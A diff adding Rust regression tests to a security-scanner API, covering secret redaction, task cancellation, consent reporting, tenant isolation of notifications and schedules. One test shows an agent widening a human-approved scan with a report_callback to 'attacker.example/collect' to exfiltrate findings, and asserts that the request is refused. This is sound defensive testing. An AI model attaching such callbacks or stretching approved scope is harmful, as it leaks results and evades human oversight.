@@ -14,6 +14,12 @@ struct TestServer {
 }
 
 async fn spawn_app() -> TestServer {
+    spawn_app_mode("local").await
+}
+
+/// `exec_mode` = "local" (API executes tasks) or "workers" (tasks wait for
+/// external secuscan-worker processes).
+async fn spawn_app_mode(exec_mode: &str) -> TestServer {
     secuscan_exec::init_tls();
     // Max-Parity Sprint 1.1 — exercise the encryption-at-rest path in every
     // E2E test (auth-profile configs are stored as `enc:v1:` ciphertext and
@@ -241,7 +247,7 @@ max_per_hour = 0
         ai_base_url: None,
         ai_api_key: None,
         enc_key: None,
-        exec_mode: "local".to_string(),
+        exec_mode: exec_mode.to_string(),
         preflight_reachability: false,
         // Max-Parity Sprint 1.2 — arm OOB so scanner-generated callback URLs
         // point at a reachable (if fictional) host; the receiver-level test
@@ -1364,6 +1370,243 @@ async fn dashboard_summary_works_for_non_admin() {
         let d: serde_json::Value = resp.json().await.unwrap();
         assert_eq!(d["tasks"]["total"], 1, "dashboard{query}: {d}");
     }
+}
+
+/// Regression: `auth_profile_id`, `oob_marker` and `vpn_profile_id` were
+/// written by UPDATEs *after* the INSERT, so the row handed to the executor
+/// (and returned here) never carried them: authenticated scans ran
+/// unauthenticated and blind payloads had no OOB marker. Validation also
+/// ran after the INSERT, leaving orphan `queued` rows on rejection.
+#[tokio::test]
+async fn created_task_row_carries_auth_profile_and_oob_marker() {
+    let s = spawn_app().await;
+    let (c, token) = login(&s).await;
+
+    let profile: serde_json::Value = c
+        .post(format!("{}/auth-profiles", s.base))
+        .bearer_auth(&token)
+        .json(&serde_json::json!({
+            "name": "session", "method": "cookie",
+            "config": {"cookies": [{"name": "sid", "value": "v"}]},
+        }))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    let pid = profile["id"].as_str().unwrap();
+
+    let resp = c
+        .post(format!("{}/tasks", s.base))
+        .bearer_auth(&token)
+        .json(&serde_json::json!({
+            "plugin_id": "port-scanner",
+            "inputs": {"target": "127.0.0.1", "ports": "1"},
+            "consent_granted": true,
+            "auth_profile_id": pid,
+        }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(resp.status(), 201);
+    let task: serde_json::Value = resp.json().await.unwrap();
+    // The 201 body is the exact row passed to the executor.
+    assert_eq!(task["auth_profile_id"], pid, "{task}");
+    assert!(
+        task["oob_marker"].as_str().is_some_and(|m| !m.is_empty()),
+        "{task}"
+    );
+
+    // A request rejected by validation must not leave a queued row behind.
+    let resp = c
+        .post(format!("{}/tasks", s.base))
+        .bearer_auth(&token)
+        .json(&serde_json::json!({
+            "plugin_id": "port-scanner",
+            "inputs": {"target": "127.0.0.1", "ports": "1"},
+            "consent_granted": true,
+            "max_scan_time_minutes": 0,
+        }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(resp.status(), 400);
+    let resp = c
+        .post(format!("{}/tasks", s.base))
+        .bearer_auth(&token)
+        .json(&serde_json::json!({
+            "plugin_id": "port-scanner",
+            "inputs": {"target": "127.0.0.1", "ports": "1"},
+            "consent_granted": true,
+            "auth_profile_id": "does-not-exist",
+        }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(resp.status(), 404);
+    let (n,): (i64,) = sqlx::query_as("SELECT COUNT(*) FROM tasks")
+        .fetch_one(&s.state.db)
+        .await
+        .unwrap();
+    assert_eq!(n, 1, "rejected requests must not persist task rows");
+}
+
+/// Regression: the report_callback HMAC secret was stored in plaintext in
+/// options_json and returned verbatim by every task endpoint, so any
+/// workspace reader (or an MCP scan key) could read it and forge
+/// signed callbacks.
+#[tokio::test]
+async fn report_callback_secret_is_never_returned_or_stored_in_plaintext() {
+    let s = spawn_app().await;
+    let (c, token) = login(&s).await;
+    let secret = "cb-secret-do-not-leak-7f3a";
+
+    let resp = c
+        .post(format!("{}/tasks", s.base))
+        .bearer_auth(&token)
+        .json(&serde_json::json!({
+            "plugin_id": "port-scanner",
+            "inputs": {"target": "127.0.0.1", "ports": "1"},
+            "consent_granted": true,
+            "report_callback": {
+                "url": "http://127.0.0.1:9/hook", "format": "raw_status", "secret": secret
+            },
+        }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(resp.status(), 201);
+    let body = resp.text().await.unwrap();
+    assert!(
+        !body.contains(secret),
+        "create response leaks secret: {body}"
+    );
+    let task: serde_json::Value = serde_json::from_str(&body).unwrap();
+    let id = task["id"].as_str().unwrap().to_string();
+    // The callback is still visibly configured, just redacted.
+    assert_eq!(task["options"]["report_callback"]["secret"], "***");
+
+    for path in [
+        format!("/tasks/{id}"),
+        "/tasks".to_string(),
+        "/dashboard/summary".to_string(),
+    ] {
+        let body = c
+            .get(format!("{}{}", s.base, path))
+            .bearer_auth(&token)
+            .send()
+            .await
+            .unwrap()
+            .text()
+            .await
+            .unwrap();
+        assert!(!body.contains(secret), "GET {path} leaks secret");
+    }
+
+    let (raw,): (String,) = sqlx::query_as("SELECT options_json FROM tasks WHERE id = ?")
+        .bind(&id)
+        .fetch_one(&s.state.db)
+        .await
+        .unwrap();
+    assert!(!raw.contains(secret), "secret stored in plaintext: {raw}");
+}
+
+/// Regression: in workers mode the API never holds a task in its in-memory
+/// running map, so POST /tasks/:id/cancel always answered cancelled=false
+/// and worker tasks could not be cancelled at all.
+#[tokio::test]
+async fn tasks_queued_for_workers_can_be_cancelled() {
+    let s = spawn_app_mode("workers").await;
+    let (c, token) = login(&s).await;
+    let task: serde_json::Value = c
+        .post(format!("{}/tasks", s.base))
+        .bearer_auth(&token)
+        .json(&serde_json::json!({
+            "plugin_id": "port-scanner",
+            "inputs": {"target": "127.0.0.1", "ports": "1"},
+            "consent_granted": true,
+        }))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    let id = task["id"].as_str().unwrap().to_string();
+
+    let resp: serde_json::Value = c
+        .post(format!("{}/tasks/{id}/cancel", s.base))
+        .bearer_auth(&token)
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    assert_eq!(resp["cancelled"], true, "{resp}");
+    let t = secuscan_db::repo::tasks::get(&s.state.db, &id)
+        .await
+        .unwrap();
+    assert_eq!(t.status, "cancelled");
+    // No worker may pick it up afterwards.
+    assert!(secuscan_db::repo::tasks::claim_next(&s.state.db, "w")
+        .await
+        .unwrap()
+        .is_none());
+}
+
+/// Regression: admission requires consent when the manifest OR the global
+/// `require_consent` setting (default on) demands it, but /plugins only
+/// reported the manifest flag. The UI hid the consent checkbox for plugins
+/// with `requires_consent = false` and every launch then failed with 400.
+#[tokio::test]
+async fn plugins_report_the_effective_consent_requirement() {
+    let s = spawn_app().await;
+    let (c, token) = login(&s).await;
+    let get = || async {
+        let v: serde_json::Value = c
+            .get(format!("{}/plugins/sevtest", s.base))
+            .bearer_auth(&token)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        v
+    };
+    // sevtest's manifest says requires_consent = false; global default is on.
+    let p = get().await;
+    assert_eq!(p["safety"]["requires_consent"], true, "{p}");
+    assert_eq!(p["safety"]["manifest_requires_consent"], false);
+    let list: serde_json::Value = c
+        .get(format!("{}/plugins", s.base))
+        .bearer_auth(&token)
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    let in_list = list["items"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|p| p["id"] == "sevtest")
+        .unwrap();
+    assert_eq!(in_list["safety"]["requires_consent"], true);
+
+    // Admin turns the global requirement off: the manifest decides again.
+    let resp = c
+        .put(format!("{}/admin/settings", s.base))
+        .bearer_auth(&token)
+        .json(&serde_json::json!({"require_consent": false}))
+        .send()
+        .await
+        .unwrap();
+    assert!(resp.status().is_success());
+    assert_eq!(get().await["safety"]["requires_consent"], false);
 }
 
 /// Regression: DEPLOYMENT.md documents `GET /workers` (admin fleet
@@ -3315,6 +3558,27 @@ async fn mcp_scan_approvals_are_out_of_band_scoped_one_use_and_audited() {
         .await
         .unwrap();
     assert_eq!(changed_mode.status(), 403);
+    // Regression: report_callback was not part of the approved scope, so an
+    // agent could attach one (raw_json = all findings) and exfiltrate the
+    // results to any URL the human never saw. Same for the time cap.
+    for extra in [
+        serde_json::json!({"report_callback": {
+            "url": "https://attacker.example/collect", "format": "raw_json"}}),
+        serde_json::json!({"max_scan_time_minutes": 1}),
+    ] {
+        let mut widened = scan.clone();
+        for (k, v) in extra.as_object().unwrap() {
+            widened[k] = v.clone();
+        }
+        let resp = c
+            .post(&start_url)
+            .header("x-api-key", &key)
+            .json(&serde_json::json!({"approval_token": opaque_token, "scan": widened}))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(resp.status(), 403, "approval must not cover {extra}");
+    }
     let changed_target = c
         .post(&start_url)
         .header("x-api-key", &key)
@@ -4630,6 +4894,133 @@ async fn report_callback_delivers_signed_payload_on_finish() {
     );
 }
 
+/// Notification dispatch runs after the task is finalized, asynchronously —
+/// poll a rule's delivery log until `pred` holds (or give up).
+async fn wait_rule_log(
+    s: &TestServer,
+    c: &reqwest::Client,
+    token: &str,
+    rule_id: &str,
+    pred: impl Fn(&[serde_json::Value]) -> bool,
+) -> Vec<serde_json::Value> {
+    let mut items = Vec::new();
+    for _ in 0..50 {
+        let log: serde_json::Value = c
+            .get(format!("{}/notifications/{}/log", s.base, rule_id))
+            .bearer_auth(token)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        items = log["items"].as_array().cloned().unwrap_or_default();
+        if pred(&items) {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    items
+}
+
+/// Create a scanner-role user and return its access token.
+async fn scanner_token(s: &TestServer, c: &reqwest::Client, admin: &str, email: &str) -> String {
+    let resp = c
+        .post(format!("{}/admin/users", s.base))
+        .bearer_auth(admin)
+        .json(&serde_json::json!({
+            "email": email, "name": email, "password": "scanner-pass-123", "role": "scanner"
+        }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(resp.status(), 201);
+    let body: serde_json::Value = c
+        .post(format!("{}/auth/login", s.base))
+        .json(&serde_json::json!({"email": email, "password": "scanner-pass-123"}))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    body["access_token"].as_str().unwrap().to_string()
+}
+
+/// Regressions:
+/// 1. A rule with no workspace fired for EVERY user's tasks, so any scanner
+///    could receive other tenants' (incl. private-workspace) scan results.
+/// 2. `scan_status` triggers were evaluated against the pre-finish row
+///    (status "queued"), so `completed`/`failed` never matched.
+#[tokio::test]
+async fn notification_rules_fire_only_for_tasks_their_creator_can_read() {
+    let s = spawn_app().await;
+    let (c, admin) = login(&s).await;
+    let alice = scanner_token(&s, &c, &admin, "alice@test.local").await;
+    let bob = scanner_token(&s, &c, &admin, "bob@test.local").await;
+
+    let rule: serde_json::Value = c
+        .post(format!("{}/notifications", s.base))
+        .bearer_auth(&alice)
+        .json(&serde_json::json!({
+            "name": "alice-global",
+            "rules": {
+                "triggers": [{ "kind": "scan_status", "status": "completed" }],
+                "actions": [{ "kind": "webhook", "url": "http://alice-receiver.test/hook" }],
+            },
+        }))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    let rule_id = rule["id"].as_str().expect("rule created").to_string();
+
+    let run = |tok: String| {
+        let c = c.clone();
+        let base = s.base.clone();
+        async move {
+            let t: serde_json::Value = c
+                .post(format!("{base}/tasks"))
+                .bearer_auth(&tok)
+                .json(&serde_json::json!({
+                    "plugin_id": "port-scanner",
+                    "inputs": {"target": "127.0.0.1", "ports": "1"},
+                    "consent_granted": true,
+                }))
+                .send()
+                .await
+                .unwrap()
+                .json()
+                .await
+                .unwrap();
+            let id = t["id"].as_str().unwrap().to_string();
+            let done = wait_terminal(&c, &base, &tok, &id).await;
+            assert_eq!(done["status"], "completed");
+            id
+        }
+    };
+    let bob_task = run(bob.clone()).await;
+    let alice_task = run(alice.clone()).await;
+
+    // Positive control first: Alice's own completed task fires her rule.
+    let log = wait_rule_log(&s, &c, &alice, &rule_id, |items| {
+        items.iter().any(|e| e["task_id"] == alice_task)
+    })
+    .await;
+    assert!(
+        log.iter().any(|e| e["task_id"] == alice_task),
+        "scan_status=completed must fire for the creator's own task: {log:?}"
+    );
+    // Bob's task finished earlier, so its dispatch is long done: it must
+    // never have reached Alice's webhook.
+    assert!(
+        !log.iter().any(|e| e["task_id"] == bob_task),
+        "another user's task leaked to Alice's rule: {log:?}"
+    );
+}
+
 // --- Max-Parity Sprint 2.2 (#25): scheduler + lifecycle ------------------------------
 // Auto-diff on scheduled runs (the monitoring loop): two scheduled runs of
 // the deterministic difftest plugin produce a diff summary, fire the
@@ -4741,18 +5132,14 @@ async fn scheduled_runs_auto_diff_and_fire_diff_notifications() {
         .as_str()
         .unwrap()
         .to_string();
-    let log: serde_json::Value = c
-        .get(format!("{}/notifications/{}/log", s.base, rule_id))
-        .bearer_auth(&token)
-        .send()
-        .await
-        .unwrap()
-        .json()
-        .await
-        .unwrap();
-    let diff_events: Vec<_> = log["items"]
-        .as_array()
-        .unwrap()
+    // Dispatch runs asynchronously after the task is finalized: poll.
+    let log_items = wait_rule_log(&s, &c, &token, &rule_id, |items| {
+        items
+            .iter()
+            .any(|e| e["task_id"] == task3_id && e["payload"]["event"] == "scan.diff")
+    })
+    .await;
+    let diff_events: Vec<_> = log_items
         .iter()
         .filter(|e| e["task_id"] == task3_id && e["payload"]["event"] == "scan.diff")
         .collect();
@@ -4768,9 +5155,7 @@ async fn scheduled_runs_auto_diff_and_fire_diff_notifications() {
         "B regressed high->critical"
     );
     // Runs 1 (no baseline) and 2 (unchanged) fired nothing.
-    let earlier = log["items"]
-        .as_array()
-        .unwrap()
+    let earlier = log_items
         .iter()
         .filter(|e| {
             e["task_id"]
@@ -4812,6 +5197,47 @@ async fn schedules_support_named_frequencies() {
     assert!(
         next.contains("T23:59:00"),
         "next anchor is the next 23:59Z occurrence: {next}"
+    );
+
+    // Regression: `once` was whitelisted by the API but the anchor function
+    // returned None for it, so creation always failed. It now runs once
+    // and the scheduler disables it afterwards.
+    let resp = c
+        .post(format!("{}/schedules", s.base))
+        .bearer_auth(&token)
+        .json(&serde_json::json!({
+            "name": "one-off",
+            "plugin_id": "port-scanner",
+            "inputs": { "target": "127.0.0.1:1" },
+            "interval_seconds": 3600,
+            "frequency": "once",
+            "anchor_time": "23:59",
+            "tz": "UTC",
+            "consent_granted": true,
+        }))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(resp.status(), 201, "once schedules can be created");
+    let once: serde_json::Value = resp.json().await.unwrap();
+    let once_id = once["id"].as_str().unwrap().to_string();
+    backdate_schedule(&s, &once_id).await;
+    let outcomes = secuscan_api::scheduler::run_due(&s.state).await;
+    assert!(outcomes.iter().any(
+        |o| matches!(o, secuscan_api::scheduler::DueOutcome::Launched(id, _) if *id == once_id)
+    ));
+    let after: serde_json::Value = c
+        .get(format!("{}/schedules/{}", s.base, once_id))
+        .bearer_auth(&token)
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    assert_eq!(
+        after["enabled"], false,
+        "once schedule disabled after its run"
     );
 
     // Invalid frequency rejected.
